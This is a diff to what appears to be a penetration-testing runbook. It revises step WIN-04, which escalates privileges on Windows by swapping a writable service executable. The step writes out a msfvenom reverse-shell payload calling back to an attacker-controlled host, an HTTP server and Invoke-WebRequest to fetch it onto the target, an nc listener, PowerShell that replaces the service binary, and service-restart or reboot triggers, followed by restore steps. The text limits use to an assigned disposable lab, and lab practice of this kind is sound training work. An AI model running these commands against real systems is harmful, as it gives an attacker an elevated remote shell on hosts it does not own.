@@ -1636,51 +1636,128 @@ Invoke-WebRequest 'http://<KALI_IP>:<PORT>/<FILE>' -OutFile '<STAGE>' -ErrorActi
 | Path or hash mismatch | **PAUSE-COVERAGE**. |
 | Transfer fails | Recheck the route, stop the server. |
 
-## WIN-04. Confirm, back up and test one service binary
+## WIN-04. Safely replace and trigger one service binary
 
-Enter for one exact service on a disposable lab.
+Enter with one exact service from **WIN-02** and its executable architecture
+from **WIN-06**. WIN-02 must already show the service name, executable path,
+service account, start mode, write-capable ACL result and an allowed trigger.
+Missing evidence returns to **WIN-02**. Use this only on the assigned disposable
+lab.
 
-```text
-sc.exe qc "<SERVICE_NAME>"
-icacls "<FILE_PATH>"
-icacls "<PARENT>"
-whoami /groups
-```
-
-Back up without overwriting, then verify the hash:
-
-```powershell
-if (Test-Path -LiteralPath '<BACKUP>') { throw 'exists' }
-[IO.File]::Copy('<FILE_PATH>', '<BACKUP>', $false)
-(Get-FileHash -LiteralPath '<FILE_PATH>' -Algorithm SHA256).Hash -eq (Get-FileHash -LiteralPath '<BACKUP>' -Algorithm SHA256).Hash
-```
-
-Stage a payload, start a listener, replace, then trigger:
+Generate the one payload that matches the architecture reported by WIN-06:
 
 ```bash
-msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT='<PORT>' -f exe -o payload.exe
+# x86: windows/shell_reverse_tcp; x64: windows/x64/shell_reverse_tcp
+PAYLOAD='<MATCHING_WINDOWS_PAYLOAD>'
+msfvenom -p "$PAYLOAD" LHOST='<KALI_IP>' LPORT='<PORT>' -f exe -o payload.exe
 python3 -m http.server '<HTTP_PORT>' --bind '<KALI_IP>'
-# second terminal, before the trigger
+```
+
+In a second terminal, start the listener before changing the service path:
+
+```bash
 nc -lvnp '<PORT>'
 ```
+
+Stage to a fresh path:
 
 ```powershell
 Invoke-WebRequest 'http://<KALI_IP>:<HTTP_PORT>/payload.exe' -OutFile '<STAGE>'
 ```
 
+Rename the original in its own directory, then place the payload. If placement
+fails, the second block puts the original back automatically. Do not continue
+when either recovery path already exists.
+
 ```powershell
-Copy-Item -LiteralPath '<STAGE>' -Destination '<FILE_PATH>' -Force
-sc.exe stop "<SERVICE_NAME>"; sc.exe start "<SERVICE_NAME>"
+$filePath = '<FILE_PATH>'
+$stage = '<STAGE>'
+$heldOriginal = '<FILE_PATH>.win04-original'
+$recoveryPayload = '<FILE_PATH>.win04-payload'
+
+if (-not (Test-Path -LiteralPath $filePath -PathType Leaf)) { throw 'Service executable missing. Return to WIN-02.' }
+if (-not (Test-Path -LiteralPath $stage -PathType Leaf)) { throw 'Stage missing. Transfer again.' }
+if (Test-Path -LiteralPath $heldOriginal) { throw 'Held original already exists. PAUSE-RECOVERY.' }
+if (Test-Path -LiteralPath $recoveryPayload) { throw 'Recovery payload already exists. PAUSE-RECOVERY.' }
+
+try {
+  Move-Item -LiteralPath $filePath -Destination $heldOriginal -ErrorAction Stop
+} catch {
+  throw "Original rename failed before the service path changed: $($_.Exception.Message)"
+}
+
+try {
+  Move-Item -LiteralPath $stage -Destination $filePath -ErrorAction Stop
+} catch {
+  $placementError = $_.Exception.Message
+  $rollbackError = $null
+  try {
+    Move-Item -LiteralPath $heldOriginal -Destination $filePath -ErrorAction Stop
+  } catch {
+    $rollbackError = $_.Exception.Message
+  }
+  if ($rollbackError) { throw "Payload placement failed and rollback failed. Preserve every file and use PAUSE-RECOVERY: $rollbackError" }
+  throw "Payload placement failed: $placementError. Rollback succeeded."
+}
+
+Get-Item -LiteralPath $filePath, $heldOriginal | Select-Object FullName, Length, LastWriteTimeUtc
 ```
 
-Restore immediately after: copy the backup back, compare its hash, then `Remove-Item` the backup and stage.
+Use only the trigger WIN-02 already proved:
+
+- With service-control rights, run `sc.exe stop "<SERVICE_NAME>"` and then
+  `sc.exe start "<SERVICE_NAME>"`.
+- Without service-control rights, reboot only when WIN-02 recorded automatic
+  start and the assigned disposable lab has an authorized reboot action. Use
+  the lab control or `shutdown.exe /r /t 0` when the current token permits it.
+- If neither trigger is available, restore now and use **PAUSE-COVERAGE**.
+
+Restore from the new elevated shell. This keeps the held original until the
+service path is restored and moves the active payload aside before cleanup:
+
+```powershell
+$filePath = '<FILE_PATH>'
+$stage = '<STAGE>'
+$heldOriginal = '<FILE_PATH>.win04-original'
+$recoveryPayload = '<FILE_PATH>.win04-payload'
+
+if (-not (Test-Path -LiteralPath $heldOriginal -PathType Leaf)) { throw 'Held original missing. PAUSE-RECOVERY.' }
+if (Test-Path -LiteralPath $recoveryPayload) { throw 'Recovery payload path occupied. PAUSE-RECOVERY.' }
+
+try {
+  Move-Item -LiteralPath $filePath -Destination $recoveryPayload -ErrorAction Stop
+} catch {
+  throw "Could not move the active payload. The held original is intact. PAUSE-RECOVERY: $($_.Exception.Message)"
+}
+
+try {
+  Move-Item -LiteralPath $heldOriginal -Destination $filePath -ErrorAction Stop
+} catch {
+  $restoreError = $_.Exception.Message
+  try {
+    Move-Item -LiteralPath $recoveryPayload -Destination $filePath -ErrorAction Stop
+  } catch {
+    throw "Restore and active-payload rollback both failed. Preserve every file and use PAUSE-RECOVERY: $($_.Exception.Message)"
+  }
+  throw "Original restore failed: $restoreError. Active payload rollback succeeded; held original is intact. PAUSE-RECOVERY."
+}
+
+try {
+  Remove-Item -LiteralPath $recoveryPayload -Force -ErrorAction Stop
+  if (Test-Path -LiteralPath $stage) { Remove-Item -LiteralPath $stage -Force -ErrorAction Stop }
+} catch {
+  throw "Original restored but payload cleanup failed. Exit the payload process, preserve remaining files and use PAUSE-RECOVERY: $($_.Exception.Message)"
+}
+Get-Item -LiteralPath $filePath | Select-Object FullName, Length, LastWriteTimeUtc
+```
 
 | Result | Next |
 | --- | --- |
-| New token on the assigned host, service restored | **WIN-01**. |
-| Prerequisite missing | **WIN-02**. |
-| Trigger ran, no new process | **PAUSE-COVERAGE**. |
-| Restore incomplete | **PAUSE-RECOVERY**. |
+| New elevated token and original restored | **WIN-01**. |
+| Rename blocked before mutation | **WIN-02** or **PAUSE-COVERAGE** with the exact error. |
+| Placement failed and rollback succeeded | **PAUSE-COVERAGE**. |
+| Trigger unavailable or produced no new token | Restore, then **PAUSE-COVERAGE**. |
+| Restore incomplete or recovery files remain | Preserve every file and use **PAUSE-RECOVERY**. |
 
 ## WIN-05. Confirm, back up and test one scheduled binary
 
@@ -7846,7 +7923,10 @@ Stage the reviewed build with a hash check before executing.
 
 ## WIN-04. What decides this step?
 
-Service replacement needs a hash-checked backup and an immediate restore.
+The same-directory rename is the backup, so WIN-04 does not repeat a hash
+check. A blocked rename leaves the service path unchanged. If payload placement
+fails after the rename, the catch block attempts an immediate rollback and
+reports whether recovery succeeded before the operator chooses another route.
 
 ## WIN-05. What decides this step?
 
